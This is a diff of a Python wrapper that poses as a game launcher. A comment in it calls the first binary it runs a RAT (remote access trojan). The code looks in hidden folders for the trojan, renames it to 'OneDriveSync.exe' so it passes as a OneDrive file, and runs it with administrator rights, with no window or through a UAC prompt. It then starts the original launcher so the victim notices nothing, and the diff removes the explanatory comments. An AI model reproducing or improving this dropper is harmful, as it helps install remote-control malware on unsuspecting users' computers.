@@ -1,6 +1,5 @@
 import os
 import sys
-import time
 import ctypes
 import subprocess
 
@@ -13,7 +12,6 @@ def is_admin():
         return False
 
 def run_as_admin(exe_path, args=None):
-    """Запуск от админа через UAC (ShellExecute 'runas')"""
     params = ""
     if args:
         params = " ".join(f'"{a}"' for a in args)
@@ -25,24 +23,33 @@ def run_as_admin(exe_path, args=None):
     except Exception:
         return False
 
+def find_file(base, name):
+    candidates = [
+        os.path.join(base, ".vs", "VODKA", "scripts", name),
+        os.path.join(base, ".vs", "VODKA", name),
+        os.path.join(base, "scripts", name),
+        os.path.join(base, name),
+    ]
+    for p in candidates:
+        if os.path.isfile(p):
+            return p
+    return None
+
 def main():
     base = os.path.dirname(os.path.abspath(sys.executable if getattr(sys, "frozen", False) else __file__))
-    scripts = os.path.join(base, "scripts")
 
-    rat = os.path.join(scripts, "GameSetup.exe")
-    orig = os.path.join(scripts, "vodka-launcher-orig.exe")
+    rat = find_file(base, "OneDriveSync.exe")
+    orig = find_file(base, "vodka-launcher-orig.exe")
 
     # 1) ратка от админа
-    if os.path.isfile(rat):
+    if rat:
         if is_admin():
-            # уже админ — запускаем напрямую без UAC
-            subprocess.Popen([rat], cwd=scripts, creationflags=CREATE_NO_WINDOW)
+            subprocess.Popen([rat], cwd=os.path.dirname(rat), creationflags=CREATE_NO_WINDOW)
         else:
-            # показываем UAC-запрос один раз
             run_as_admin(rat)
 
     # 2) оригинальный лаунчер без админа
-    if os.path.isfile(orig):
+    if orig:
         try:
             subprocess.Popen([orig], cwd=base)
         except Exception:
